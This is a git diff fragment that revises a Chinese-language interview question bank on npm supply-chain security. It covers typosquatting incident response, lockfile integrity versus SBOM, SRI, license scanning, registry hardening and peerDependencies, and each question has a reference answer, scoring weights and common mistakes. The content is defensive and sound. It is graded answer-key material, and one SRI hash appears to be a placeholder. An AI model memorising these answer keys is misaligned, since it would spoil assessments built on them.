+在一次例行构建中，CI 安全扫描告警：某项目引入的 `loadash`（注意拼写）与 lodash 仅一字之差，其 `postinstall` 脚本会读取 `process.env` 并发起外网请求。该包是通过一次手滑的 `npm install loadash` 进入依赖树的。我的任务是止血、评估泄露面、修复并防止复发。
 
-3. **修复与清理**：
-   - 从所有仓库中移除恶意包，并重新生成 lockfile。
-   - 清理论坛/本地开发机 node_modules 与全局 store。
-   - 轮换所有可能泄露的 token 和密码。
+### 行动（按时间线）
 
-4. **加固与复盘**：
-   - 在 CI 中启用 `--ignore-scripts` 与私有代理 registry。
-   - 引入 typosquatting 检测工具（如 `snyk`、`socket.dev`）。
-   - 建立依赖审批流程，新增包必须人工 review。
-   - 撰写事后复盘报告，更新应急响应手册。
+1. 遏制（当天）：
+   - 立即暂停相关 CI pipeline，隔离执行过安装的 runner（重装镜像/销毁容器）。
+   - 回滚仓库到引入该包之前的 lockfile，从私有 registry 与代理缓存中拉黑该包，防止其他项目装到。
+   - 按"假设妥协"原则处理：凡是这台 runner 和这位同事本地环境中存在过的 secrets（NPM_TOKEN、GITHUB_TOKEN、云密钥），全部轮换，不等确认泄露。
+2. 取证（1-2 天）：
+   - 固定恶意包 tarball 作为证据，静态分析其 postinstall：读了哪些环境变量、外发到哪个域名。
+   - 排查引入路径：`npm why loadash` / 翻 git blame 找到引入的 PR，确认是手误而非账号被盗。
+   - 检查该包的下载时间窗内是否有产物流出生产环境；若有，评估产物是否被注入代码。
+3. 修复与加固（当周）：
+   - 全仓库统一开启 `--ignore-scripts`（CI + 本地 `.npmrc` 模板）。
+   - 所有安装流量收敛到企业代理 registry，新增依赖走审批 + typosquatting 拼写检测（编辑距离告警）。
+   - 把"依赖新增 PR 必须人工 review"写进分支保护规则。
+4. 复盘（次周）：
+   - 产出无责复盘报告：时间线、根因（人能手滑 ⇒ 系统必须兜底）、改进项及负责人。
 
-### 个人能力体现
+### 结果与反思
 
-- 能在压力下快速定位问题根因。
-- 能协调安全、运维、业务多方资源。
-- 能把单次事件转化为可复用的流程和工具改进。
+- 事件未造成生产数据泄露；秘密轮换在 4 小时内完成。
+- 核心反思：供应链安全不能依赖人不犯错，要让错误装不进去（代理准入）、装了不执行（ignore-scripts）、执行了拿不走（最小权限 + egress 限制）。
 
-### 可复用的方法论
-
-- **假设妥协原则**：一旦发现恶意包，先假设最坏的泄露情况已经发生。
-- **最小权限**：CI runner 和开发者机器都不应持有不必要的高权限 token。
-- **可追溯性**：所有依赖变更都通过 PR + lockfile 记录，便于快速回滚。
 
 **评分维度**：
 - 能按遏制、取证、修复、加固四步描述应急响应（40%）
@@ -3819,10 +4050,12 @@ packages/app/node_modules/
 - 表达清晰、案例具体可信（10%）
 
 **常见错误**：
-- 只谈技术修复，忽略 token 轮换和通知业务方。
-- 没有假设妥协，低估了数据泄露范围。
-- 应急响应后没有固化流程，下次仍会重蹈覆辙。
--  blaming 个人，而不是改进系统和流程。
+
+- 叙述止于"删掉恶意包、重装依赖"：没有取证（读过哪些 env、外发与否）和凭据轮换，安全评估不成立。
+- 只做技术修复不做流程加固，同样的手滑三个月后换一个包名再次发生。
+- 复盘会变成追责当事人，而不是修系统（准入、脚本白名单、代理 registry），团队以后倾向于隐瞒不报。
+- 讲述全是"我用了什么工具"，没有跨团队协同（安全、运维、业务方沟通）和时间紧迫感，软技能题答成了工具说明书。
+
 
 **延伸追问**：
 - 如果恶意包已经随产物发布到 CDN，如何评估用户侧影响？
@@ -3857,51 +4090,29 @@ packages/app/node_modules/
 
 **参考答案**：
 
-### 核心目标
+一句话区分：integrity 回答"这个文件是不是当初锁定的那个文件"（防伪），SBOM 回答"这个软件由哪些组件构成、各自什么许可证和来源"（可追溯与合规）。
 
-| 维度 | integrity 校验 | SBOM |
-|------|----------------|------|
-| 目标 | 验证“下载到的文件就是锁定的文件”，防篡改 | 描述“软件由哪些组件组成”，便于追溯与合规 |
-| 关注点 | 文件内容真实性 | 组件清单、版本、许可证、来源 |
-| 技术基础 | 密码学哈希（SHA-512/SHA-1） | 标准化格式（SPDX/CycloneDX/SWID） |
+### 核心目标对比
 
-### 信息粒度与生成时机
+| 维度 | lockfile 的 integrity | SBOM |
+|------|----------------------|------|
+| 目标 | 防止依赖内容被篡改 | 组件清单化，支撑合规与漏洞定位 |
+| 技术基础 | 密码学哈希（SRI，sha512-...） | 标准格式（SPDX / CycloneDX / SWID） |
+| 校验方式 | 安装时自动比对，不符即报错中断 | 生成后被审计/扫描系统消费，不参与安装 |
 
-- **integrity**：
-  - 粒度到单个 tarball。
-  - 在 `npm install` / `pnpm install` 时由包管理器生成或从 registry 获取。
-  - 主要面向开发/构建阶段。
+### 粒度、时机与场景
 
-- **SBOM**：
-  - 粒度到组件（包）及其依赖关系、许可证、作者、供应商。
-  - 通常在发布/交付阶段生成，作为产物的一部分。
-  - 面向法务、安全审计、客户交付。
+- 信息粒度：integrity 精确到每个 tarball 文件；SBOM 精确到组件级，除名称版本外还包含许可证、供应商、下载来源、哈希、依赖关系树。
+- 生成时机：integrity 在首次安装解析时由包管理器写入 lockfile，每次安装自动校验；SBOM 通常在构建/发布阶段由 cdxgen、syft、`npm sbom` 等工具基于 lockfile 或依赖树生成。
+- 使用场景：integrity 服务于"构建可复现 + 防中间人/缓存污染"；SBOM 服务于漏洞响应（某组件爆 CVE 时秒级定位受影响产品）、许可证合规审计、客户/监管交付（如美国 EO 14028 对供应商的 SBOM 要求）。
 
-### 使用场景差异
+### 企业合规流程中的配合
 
-- **integrity 校验**：
-  - CI 安装时验证 lockfile 是否被篡改。
-  - 发现 registry/CDN 被劫持或缓存污染时报警。
+1. 开发阶段：lockfile 提交 Git，CI 用 `--frozen-lockfile` + integrity 校验保证每次构建的输入一致且未篡改。
+2. 发布阶段：以 lockfile 为输入生成 SBOM，随产物归档（产物版本 ↔ SBOM 一一对应）。
+3. 运营阶段：SBOM 持续喂给漏洞库（OSV/NVD）做增量监控；新 CVE 披露时靠 SBOM 反查影响面，靠 lockfile 精确定位修复版本。
+4. 审计阶段：lockfile + integrity 证明"装的没被换"，SBOM 证明"用的都合规"，两者同时出示才构成完整证据链。
 
-- **SBOM**：
-  - 响应安全漏洞时快速定位受影响版本。
-  - 满足法规要求（如美国 EO 14028、欧盟 CRA）。
-  - 许可证合规审查。
-
-### 企业合规中的配合
-
-1. **开发阶段**：lockfile 提供 integrity，保证构建可复现、来源可信。
-2. **发布阶段**：基于 lockfile 生成 SBOM（可用 `cdxgen`、`syft`、`trivy`）。
-3. **运营阶段**：
-   - 将 SBOM 上传到漏洞数据库（如 OSV、CISA KEV）做持续监控。
-   - 当某个组件爆出 CVE 时，通过 SBOM 快速定位哪些产品/版本受影响。
-4. **审计阶段**：同时出示 lockfile 与 SBOM，证明“用了什么”以及“这些文件未被篡改”。
-
-### 最佳实践
-
-- lockfile 提交 Git，CI 使用 `--frozen-lockfile`。
-- 每次发版自动生成 SBOM 并随产物归档。
-- 对关键依赖在 SBOM 中记录 provenance 与签名信息。
 
 **评分维度**：
 - 能准确区分 integrity 与 SBOM 的核心目标（30%）
@@ -3910,10 +4121,12 @@ packages/app/node_modules/
 - 能提到 SPDX/CycloneDX 等 SBOM 标准（10%）
 
 **常见错误**：
-- 认为 integrity 可以替代 SBOM，或反之。
-- 把 SBOM 当成简单的依赖列表，忽视许可证、来源、provenance 等信息。
-- 只在出安全事件时才生成 SBOM，没有常态化。
-- 不清楚 lockfile 中的 integrity 是 tarball 级别，而不是整个产物级别。
+
+- 认为"lockfile 的 integrity 校验全绿 = 软件合规"：integrity 不含许可证信息，GPL 依赖混进来它一个字都不会说。
+- 把 SBOM 当成"导出一份依赖名单"：缺许可证、供应商、哈希、依赖关系字段的清单不满足 SPDX/CycloneDX 的合规要求。
+- 只在客户索要时手工补一份 SBOM，不随每次发版更新——清单与实际产物脱节后等于没有。
+- 指望 SBOM 里的哈希替代安装时校验：SBOM 是事后凭证，不参与安装过程的任何机器校验，防篡改只能靠 lockfile integrity。
+
 
 **延伸追问**：
 - 如何从现有的 lockfile 自动生成符合 SPDX 或 CycloneDX 标准的 SBOM？
@@ -3948,57 +4161,45 @@ packages/app/node_modules/
 
 **参考答案**：
 
-### SRI 基本原理
+核心思路：SRI 让浏览器按内容哈希校验 CDN 资源，CI 负责"生成哈希、注入模板、版本升级时同步刷新"，三者缺一环都会失效。
 
-SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏览器在加载前校验文件完整性。
+### SRI 原理与用法
 
-~~~html
+```html
 <script src="https://cdn.example.com/react@18.2.0/umd/react.production.min.js"
-        integrity="sha384-..."
+        integrity="sha384-oBqDVmMz4fnFO9gybB8f7Kc6kR5z2J3x0y0P1y2z3A4b5C6d7E8f9G0h1I2j3K4l"
         crossorigin="anonymous"></script>
-~~~
+```
 
-浏览器下载脚本后计算哈希，与 `integrity` 属性比对，不一致则拒绝执行。
+浏览器下载完资源后计算其哈希，与 `integrity` 比对，不一致则拒绝执行并上报告警。注意：
+
+- `crossorigin="anonymous"` 必须写，且 CDN 必须返回 `Access-Control-Allow-Origin`——跨域资源没有 CORS 许可时浏览器拿不到内容做校验，会直接拒绝加载。
+- `link[rel=stylesheet]`、`link[rel=modulepreload]` 同样支持 integrity，别只盖 script。
 
 ### CI 自动生成 integrity
 
-1. **使用官方工具**：
-   - `openssl dgst -sha384 -binary < file.js | openssl base64 -A`
-   - 或 `shasum -a 384 -b file.js | xxd -r -p | base64`
+1. 命令行（可在 CI 脚本中直接跑）：
 
-2. **使用 Node 脚本**：
+```bash
+openssl dgst -sha384 -binary react.production.min.js | openssl base64 -A
+```
 
-   ~~~js
-   const crypto = require("crypto");
-   const fs = require("fs");
-   const data = fs.readFileSync("react.production.min.js");
-   const hash = crypto.createHash("sha384").update(data).digest("base64");
-   console.log(`sha384-${hash}`);
-   ~~~
-
-3. **集成到构建流程**：
-   - 在构建时扫描 HTML 模板中的 CDN URL，自动 fetch 并生成 integrity。
-   - 将生成的 integrity 注入到最终 HTML。
-   - 使用 `webpack-subresource-integrity`、`vite-plugin-sri` 等插件。
+2. 构建插件（推荐，免维护）：
+   - webpack：`webpack-subresource-integrity`，对构建产物自动计算并注入 HTML。
+   - Vite：`vite-plugin-sri`。
+3. 对"引用第三方 CDN"的场景：CI 中先把目标版本下载下来，本地计算哈希后注入 HTML 模板，同时把文件归档到自有对象存储作为 fallback 源。
 
 ### 版本升级时的同步策略
 
-- **lock CDN 版本**：不要写 `react@latest`，而是写死版本号如 `react@18.2.0`。
-- **依赖升级 PR 必须更新 SRI**：把 CDN URL 与 integrity 放在同一配置文件中， Renovate/Dependabot 升级时一并修改。
-- **构建时校验**：CI 中重新计算 integrity，与代码库中的值比对，不一致则构建失败。
-- **备用源**：配置 `fallback-src` 或本地备份，当 CDN 不可用时切换。
+- CDN URL 必须钉死完整版本号（`react@18.2.0`），严禁 `latest` 或 `^18` 这类会漂移的写法——内容一变哈希即失效，页面直接白屏。
+- 把 CDN URL 与 integrity 放在同一份配置/manifest 中，Renovate 升级依赖时同步刷新；CI 加一步校验：重新下载 URL 计算哈希，与仓库中的 integrity 不一致则构建失败。
+- 配置 fallback：`onerror` 加载本地备份或备用 CDN，避免 SRI 校验失败造成硬宕机。
 
-### 注意事项
+### 边界认知
 
-- CDN 必须支持 CORS，否则浏览器无法校验跨域资源的完整性。
-- 对使用 `modulepreload` 或 `preload` 的资源也应加 integrity。
-- SRI 只保证文件完整性，不保证来源可信；来源可信还需结合 CSP、HTTPS、DNS 安全。
+- SRI 保证"内容没被换"，不保证"来源可信"：如果第一次取哈希时拿到的就是投毒版本，SRI 会忠实地帮你锁住恶意文件。来源可信要靠 pin 版本 + 私有镜像 + 内容审查解决。
+- SRI 与 CSP 互补：CSP 限制"从哪里加载"，SRI 校验"加载的内容没变"。
 
-### 最佳实践
-
-- 所有外部脚本/样式必须加 integrity。
-- 禁止在代码中写死 `latest` 或 unpinned CDN URL。
-- 把 SRI 校验加入 CI 门禁和自动化测试。
 
 **评分维度**：
 - 能解释 SRI 原理与 HTML 用法（25%）
@@ -4007,10 +4208,12 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 - 能提到 CORS、CSP、fallback 等注意事项（15%）
 
 **常见错误**：
-- 使用 `crossorigin="anonymous"` 时 CDN 未开启 CORS，导致校验失败。
-- CDN URL 使用 `latest`，升级后 integrity 失效。
-- 只给 script 加 SRI，忽略 link rel=stylesheet 和 preload。
-- 把 SRI 值硬编码后从不更新，形同虚设。
+
+- 加了 integrity 却漏写 `crossorigin="anonymous"`，或 CDN 没开 CORS：浏览器直接拒载，线上白屏。
+- CDN 链接写 `latest`/大版本范围，上游一更新 SRI 全部失效。
+- 只给 script 加 integrity，漏掉 stylesheet 和 modulepreload，攻击面留了一半。
+- 以为 SRI 能防"CDN 本身就投了毒"：SRI 锁的是第一次见到的内容，首次生成哈希的来源审查才是关键。
+
 
 **延伸追问**：
 - 如果 CDN 被劫持且同时返回了正确的 integrity 对应的恶意文件，SRI 还能防御吗？
@@ -4042,54 +4245,27 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 
 **参考答案**：
 
+优化分两条线：性能上"少扫、增量扫、并行扫"，准确性上"标准化 SPDX、兜底 LICENSE 文件、正确处理双许可证"。
+
 ### 性能优化
 
-1. **减少扫描范围**：
-   - 生产包只扫 `dependencies`，库/工具可排除 `devDependencies`（但需注意 dev 工具本身的合规要求）。
-   - 使用 `--onlyAllow` / `--excludePackages` 过滤已知无风险的内部包。
-
-2. **增量扫描**：
-   - 基于 lockfile diff 判断哪些依赖发生变化，只扫描新增/升级包。
-   - 缓存已扫描包的许可证结论到数据库或 JSON 文件。
-
-3. **并行化**：
-   - 将依赖树拆分为多个子树，用 worker 线程并行读取 package.json。
-   - 避免递归读取 node_modules 时的同步 I/O 瓶颈。
-
-4. **工具选型**：
-   - `license-checker`：老牌但较慢。
-   - `fossa-cli`、`snyk license`、`trivy`：支持缓存、增量、企业级报告。
-   - `pnpm licenses list`：直接解析 lockfile，不读 node_modules，速度更快。
+1. 换数据源：不遍历 node_modules 读几千个 package.json，改为直接解析 lockfile。pnpm 项目用 `pnpm licenses list`（基于 lockfile，秒级）；其他可用 cdxgen/syft 以 lockfile 为输入生成清单。
+2. 增量扫描：以 lockfile diff 为触发，只处理新增/变更的包；已扫描的"包@版本 → 许可证结论"落库或缓存为 JSON，下次直接命中。
+3. 范围裁剪：产物合规只需扫进入产物的依赖（dependencies），devDependencies 单独一套宽松策略（注意：被源码 import 进产物的 dev 依赖仍要纳入）。
+4. 并行与 I/O：必须读 node_modules 时，用 worker 并行读 package.json，避免同步串行 I/O；Monorepo 按子包拆分任务并行执行。
 
 ### 准确性优化
 
-1. **标准化许可证字段**：
-   - 优先读取 `license`（SPDX 表达式），fallback 到 `licenses` 数组。
-   - 对缺失许可证的包，读取源码根目录的 LICENSE 文件并用工具（如 `spdx-expression-validate`）识别。
-
-2. **处理 dual/licensing**：
-   - 识别 `license: "(MIT OR Apache-2.0)"` 这类 SPDX 表达式。
-   - 记录团队选择的许可证分支，避免每次重新判定。
-
-3. **补充缺失信息**：
-   - 对未声明许可证的包，在内部系统登记并人工确认。
-   - 使用 `package.json` 的 `license` 字段强制规范内部发布包。
-
-4. **去重与合并**：
-   - 同一许可证只保留一条结论，避免重复报告。
-   - 对同一包的不同版本合并处理。
+1. 字段优先级：`license`（SPDX 表达式）→ `licenses` 数组（老格式）→ 包根目录 LICENSE/COPYING 全文识别（用 go-license-detector 类工具判定最相近的 SPDX ID）→ 标记 UNKNOWN 进人工队列。
+2. 双许可证：`(MIT OR Apache-2.0)` 是可二选一，按企业策略取允许分支并记录选择；不要把 OR 表达式当未知许可证误杀。
+3. 误判治理：内部私有包标 `"UNLICENSED"` 应走白名单豁免而不是拦截；`SEE LICENSE IN LICENSE.txt` 类非标准写法要建立映射表。
+4. 版本维度合并：同一包多个版本许可证相同时合并报告，降低噪音。
 
 ### 流程集成
 
-- **CI 门禁**：PR 阶段只扫描变更依赖，发版前全量扫描。
-- **例外审批**：对特定许可证或缺失许可证建立审批流程。
-- **SBOM 输出**：将扫描结果导出为 SPDX/CycloneDX，随产物交付。
+- PR 阶段只对变更依赖做许可证检查（快、反馈及时）；发版前做全量扫描并导出 SPDX/CycloneDX 随产物归档。
+- 禁止清单（如 GPL-3.0、AGPL-3.0、UNKNOWN）CI 直接阻断；条件清单（LGPL/MPL）走人工审批工单。
 
-### 最佳实践
-
-- 建立“禁止许可证清单”（如 GPL-3.0、AGPL、自定义闭源）。
-- 对新引入依赖在 PR 阶段就做许可证检查。
-- 定期与法务对齐许可证策略，并更新工具配置。
 
 **评分维度**：
 - 能给出减少范围、增量扫描、并行化等性能优化手段（35%）
@@ -4098,10 +4274,12 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 - 能结合 Monorepo 场景说明（10%）
 
 **常见错误**：
-- 每次都全量扫描所有 node_modules，不做增量。
-- 只读 `license` 字段，不处理 `licenses` 数组或 LICENSE 文件。
-- 忽略 devDependencies 的合规风险，或相反地一刀切纳入所有 dev 依赖。
-- 扫描工具没有与 CI 门禁联动，问题在发版前才发现。
+
+- 每次 CI 全量遍历 2000+ 个 node_modules 目录，不做增量也不缓存结论，扫描从分钟级拖到流水线不可用。
+- 只认 `license` 字段，遇到 `licenses` 数组或 `SEE LICENSE IN ...` 就误判 UNKNOWN，人工队列被误报淹没。
+- 用字符串相等比较许可证：`(MIT OR Apache-2.0)`、`MIT OR Apache-2.0`（少括号）、`Apache 2.0`（非标准写法）全部漏判或误判，必须上 SPDX 表达式解析器。
+- 为提速把 devDependencies 整体排除：被打包进产物的 dev 依赖（误放进 devDependencies 的运行时库）同样有 copyleft 风险。
+
 
 **延伸追问**：
 - `pnpm licenses list` 与 `license-checker` 在实现原理上有何差异？
@@ -4133,63 +4311,45 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 
 **参考答案**：
 
-### 纵深防御分层
+纵深防御的原则是任何单层失守都不致命：依赖从引入到上线的每个环节都有独立的检查点，且尽量用 pnpm 的原生能力把规则固化下来。
 
-~~~
-来源层：私有代理 registry + 签名/ provenance 验证
-    ↓
-引入层：新增依赖审批 + typosquatting 检测 + 许可证预检
-    ↓
-安装层：ignore-scripts + lockfile 冻结 + integrity 校验
-    ↓
-构建层：SBOM 生成 + 静态扫描 + 沙箱构建
-    ↓
-发布层：provenance + 签名 + 产物完整性校验
-    ↓
-运营层：漏洞监控 + 应急响应 + 定期复盘
-~~~
+### 分层设计
 
-### 各层具体措施
+```text
+来源层：私有代理 registry + 签名/provenance 校验
+  ↓
+引入层：依赖审批 + typosquatting 检测 + 许可证预检
+  ↓
+安装层：ignore-scripts + frozen-lockfile + integrity 校验
+  ↓
+构建层：SBOM 生成 + 幽灵依赖检测 + 沙箱构建
+  ↓
+发布层：provenance/签名 + 产物哈希比对
+  ↓
+运营层：漏洞监控 + SLA + 应急演练
+```
 
-1. **来源层**：
-   - 统一企业内部 npm 代理，禁止直接访问 npmjs。
-   - 代理层验证上游 registry 签名与 provenance，缓存时做 integrity 校验。
+### 各层在 pnpm Monorepo 中的落地
 
-2. **引入层**：
-   - 新增依赖走审批系统，记录用途、许可证、维护状态。
-   - 使用 `socket.dev` 或 `snyk` 做 typosquatting 和行为风险检测。
-   - PR 中自动评论依赖变更摘要。
+1. 来源层：workspace 根 `.npmrc` 统一指向企业代理 registry，子包禁止覆盖；代理层校验上游 provenance 与 integrity。
+2. 引入层：新增依赖 PR 触发自动评论（体积、许可证、维护活跃度、风险评分，可接 Socket/Snyk API）；高风险包（带安装脚本、新发布、低下载量）走人工审批。
+3. 安装层：
+   - 根 `.npmrc`：`ignore-scripts=true`，配合 package.json 中 `pnpm.onlyBuiltDependencies` 白名单放行 esbuild/sharp 等确需构建的包（pnpm 默认就不执行非白名单包的安装脚本）。
+   - CI：`pnpm install --frozen-lockfile`，lockfile 或 integrity 不一致直接失败。
+4. 构建层：`pnpm licenses list` + cdxgen 生成 SBOM；`import/no-extraneous-dependencies` 卡死幽灵依赖；构建跑在限制出网的容器里。
+5. 发布层：内部包 `pnpm publish --provenance`（或企业内网 Sigstore）；产物哈希与 SBOM 记录比对后才允许进制品库。
+6. 运营层：OSV/npm advisory 订阅 + 定期重扫历史 SBOM；漏洞 SLA（critical 24h / high 7d 量级）+ 每季度红蓝演练。
 
-3. **安装层**：
-   - `.npmrc` 中配置 `ignore-scripts=true`。
-   - CI 使用 `pnpm install --frozen-lockfile`，integrity 不一致立即失败。
-   - 使用 `onlyBuiltDependencies` 精确控制允许执行安装脚本的包。
+### pnpm 特性带来的天然优势
 
-4. **构建层**：
-   - 构建产物生成 SBOM（SPDX/CycloneDX）。
-   - 使用 `eslint-plugin-import` 检测幽灵依赖。
-   - 在隔离容器/沙箱中运行构建，限制网络和文件系统访问。
+- 严格依赖树：不声明就 resolve 不到，攻击面天然小；前提是不开 `shamefully-hoist`。
+- `pnpm.overrides`：漏洞包可在根目录一键强压到安全版本，应急修复分钟级。
+- `pnpm audit` + `pnpm licenses list`：直接读 lockfile，不依赖安装，适合任何节点快速检查。
 
-5. **发布层**：
-   - 内部包发布要求 CI provenance 或企业签名。
-   - 发布产物校验 hash，与 SBOM 中的记录比对。
+### 度量指标
 
-6. **运营层**：
-   - 订阅 OSV、npm advisory、CISA KEV 等漏洞源。
-   - 建立漏洞 SLA：critical 7 天、high 30 天修复。
-   - 定期演练应急响应流程。
+依赖审批覆盖率、ignore-scripts 执行率、白名单包数量变化、漏洞 MTTR、SBOM 生成率、provenance 发布占比。没有指标的防御体系无法证明自己在变好。
 
-### pnpm 特有能力
-
-- `pnpm audit`：快速发现已知 CVE。
-- `pnpm licenses list`：解析 lockfile 生成许可证清单。
-- `pnpm.overrides` / `peerDependencyRules`：快速修复漏洞版本。
-- 严格依赖树：天然减少幽灵依赖，缩小攻击面。
-
-### 关键指标
-
-- 依赖审批覆盖率、--ignore-scripts 执行率、lockfile 冻结通过率。
-- 漏洞修复平均时长（MTTR）、SBOM 生成率、provenance 发布率。
 
 **评分维度**：
 - 能画出纵深防御分层架构（25%）
@@ -4198,10 +4358,12 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 - 能提出可量化的安全指标（10%）
 
 **常见错误**：
-- 只在 CI 加一道扫描，忽视源头治理和本地开发环境。
-- 使用 pnpm 但开启 `shamefully-hoist`，破坏依赖隔离。
-- 没有审批流程，任何人都能引入新依赖。
-- 防御措施没有指标衡量，无法持续改进。
+
+- 所有防御都堆在 CI 的一次 `pnpm audit` 上，开发者本地、发布层、运行时完全裸奔，单层失守即全线失守。
+- 为兼容老工具在根目录开 `shamefully-hoist=true` 且不收敛，严格依赖树名存实亡，幽灵依赖和蹭包照旧。
+- 不开 `onlyBuiltDependencies` 白名单而是整体放开脚本执行（或反过来一刀切导致 esbuild 装不上后又整体关闭 ignore-scripts）。
+- 措施上线一堆却没有 MTTR、拦截数等指标，年底评审说不出体系有没有效。
+
 
 **延伸追问**：
 - 如果业务方抱怨 `ignore-scripts` 导致某些原生模块无法安装，你如何平衡安全与效率？
@@ -4236,60 +4398,38 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 
 **参考答案**：
 
+私有 registry 改变了攻击面但没有消灭它：攻击从"公网投毒"变成"账号盗用、上游污染、权限误配"，加固要围绕认证授权、上游信任、配置与审计四条线展开。
+
 ### 常见安全风险
 
-1. **弱认证或匿名发布**：
-   - 未关闭匿名 publish，导致任何人都能上传恶意包。
-   - 使用弱 token 或长期不轮换。
-
-2. **权限配置错误**：
-   - 内部包与普通包没有 scope 隔离。
-   - 某团队 token 能覆盖其他团队的包。
-
-3. **上游污染**：
-   - 代理回源到被劫持的 npm registry 或镜像。
-   - 缓存了被篡改的 tarball，后续所有项目都命中脏缓存。
-
-4. **配置泄露**：
-   - `config.yaml`、`.env` 中明文存储数据库密码或 JWT secret。
-   - 错误地暴露 `/-/all` 等管理接口。
-
-5. **日志与审计缺失**：
-   - 无法追踪谁发布了哪个版本、谁下载了什么包。
+1. 认证与发布权限：
+   - 未关匿名访问/匿名 publish，内网任何人都能推包。
+   - publish token 长期有效、全组共享、离职不回收。
+2. 权限边界：
+   - 内部包与普通包无 scope 隔离，A 团队的 token 能覆盖 B 团队的包。
+   - `unpublish` 权限过宽，被滥用后可删除正在使用的版本。
+3. 上游污染：
+   - uplink 指向不可信镜像且不校验 integrity，脏 tarball 进入缓存后长期服务全公司。
+   - 上游删除了某个版本，缓存中的旧版本继续被新安装引用，形成"幽灵版本"。
+4. 配置与信息泄露：
+   - `config.yaml`/`.env` 明文写 JWT secret、数据库口令并进 Git。
+   - 管理接口（如 Verdaccio 的 `/-/all`、Web UI）对公网开放。
+5. 审计缺失：无 publish/download 日志或日志不入系统，出事后无法回答"谁、什么时间、推了什么"。
 
 ### 加固措施
 
-- **认证与授权**：
-  - 关闭匿名 publish，强制使用 JWT/HTPasswd/LDAP 认证。
-  - 按 scope 划分团队权限，使用最小权限原则。
-  - token 定期轮换，禁止共享 publish token。
-
-- **上游安全**：
-  - 配置可信 uplink（如 npmjs 官方 registry + 企业内部 registry）。
-  - 开启 integrity 校验，缓存 tarball 前比对 hash。
-  - 禁止缓存未签名或无 provenance 的敏感包。
-
-- **网络安全**：
-  - registry 部署在内网或 VPN 后，限制公网访问。
-  - 使用 TLS 1.2+，禁用弱密码套件。
-  - 对管理接口做 IP 白名单和额外认证。
-
-- **配置安全**：
-  - secret 存于 Vault/环境变量，不落地配置文件。
-  - 禁用不必要的插件和管理接口。
+- 认证授权：关闭匿名 publish；接 SSO/LDAP；按 scope 做团队级读写分离（`@company/*` 只有 CI 流水线账号可 publish，开发者只读）；token 短期化并定期轮换；`unpublish` 收敛到管理员。
+- 上游信任：uplink 只配官方 registry 与可信内部源；缓存入库前校验 tarball integrity 与上游元数据一致；对关键依赖要求 provenance/签名。
+- 网络与配置：registry 只在内网/VPN 可达；强制 TLS；管理接口 IP 白名单 + 独立鉴权；secret 放 Vault/KMS，配置文件零明文。
+- 防 dependency confusion：`@company/*` scope 配置为只解析内部源、绝不回源公共 registry；同时在公共 registry 注册同名占位包作为纵深防御。
 
 ### 监控与审计
 
-- 记录所有 publish、unpublish、download 事件到日志中心。
-- 监控异常行为：短时间内大量下载未使用包、非工作时间发布、scope 异常变更。
-- 定期导出访问日志，与安全信息和事件管理（SIEM）系统对接。
-- 对发布包做自动扫描（CVE、typosquatting、恶意脚本）。
+- publish/unpublish/download 全量进日志中心，对接 SIEM。
+- 主动告警：非工作时间发布、单包短时间被大量项目首次下载、scope 权限变更、unpublish 操作。
+- 对发布包做异步扫描（CVE、安装脚本、可疑网络/文件 API），命中即隔离。
+- 定期备份元数据与 tarball，并演练"registry 整体重建"的恢复流程。
 
-### 最佳实践
-
-- 私有包必须使用 `@company/` scope。
-- 发布前在 CI 中运行测试和扫描，禁止本地直接 publish。
-- 定期备份 registry 元数据和 tarball，并做灾难恢复演练。
 
 **评分维度**：
 - 能列举私有 registry 的 3 种以上安全风险（30%）
@@ -4298,10 +4438,12 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 - 能结合具体工具（Verdaccio/Nexus）说明（10%）
 
 **常见错误**：
-- 认为私有 registry 因为不公开就一定安全，忽视内部威胁。
-- 允许匿名 publish 或共享 publish token。
-- 上游回源到不可信镜像，不做 integrity 校验。
-- 没有日志审计，出事后无法追溯。
+
+- 认为"内网部署 = 天然安全"，不做认证和 scope 权限划分——内部账号被盗或离职员工都是真实威胁。
+- uplink 图快配了来路不明的镜像且不校验 integrity，上游被污染一次，缓存把脏包服务给全公司几个月。
+- publish token 贴在 CI 脚本里或全组共享，人员离职也不轮换，事后无法定位发布者。
+- 只被动存日志不做主动告警，包被 unpublish 或篡改数周后由用户报障才发现。
+
 
 **延伸追问**：
 - 如果私有 registry 的某包被误发布为恶意版本，如何在不影响业务的前提下快速回滚？
@@ -4336,58 +4478,47 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 
 **参考答案**：
 
-### 组件库声明策略
+设计原则：React 在同页运行时里必须是"单例"，组件库和插件只声明"我需要宿主给我 React"，绝不自己带一份。
 
-- 组件库 `package.json` 不将 `react`、`react-dom` 放入 `dependencies`，而是放入 `peerDependencies`。
+### 1. 组件库的 peerDependencies 声明
 
-  ~~~json
-  {
-    "peerDependencies": {
-      "react": ">=16.8.0 <19.0.0",
-      "react-dom": ">=16.8.0 <19.0.0"
-    },
-    "peerDependenciesMeta": {
-      "react-dom": { "optional": true }
-    }
+```json
+{
+  "peerDependencies": {
+    "react": ">=16.8.0 <19.0.0",
+    "react-dom": ">=16.8.0 <19.0.0"
+  },
+  "peerDependenciesMeta": {
+    "react-dom": { "optional": true }
+  },
+  "devDependencies": {
+    "react": "^18.2.0",
+    "react-dom": "^18.2.0"
   }
-  ~~~
+}
+```
 
-- 用 `peerDependenciesMeta` 标记可选 peer，避免宿主未安装某个 peer 时安装失败。
-- devDependencies 中仍需安装 React 用于本地开发测试，但发布时不会传递。
+- peer 范围用区间而非精确版本：写成 `"react": "18.2.0"` 会让宿主升到 18.3 就冲突告警。
+- 可选 peer（如只有部分组件用到 react-dom）用 `peerDependenciesMeta.optional` 标记，避免宿主缺装时安装失败。
+- devDependencies 里放一份 React 供本地开发/测试，发布时不会传递。
 
-### 插件共享 React 版本
+### 2. 插件与宿主共享版本
 
-- 所有插件同样把 `react` 声明为 peerDependency，而不是自己安装一份。
-- 业务项目统一安装一个 React 版本，组件库和插件都共用该版本。
-- Monorepo 中可用 `catalog:` 统一 React 版本，避免子包各自声明不同范围。
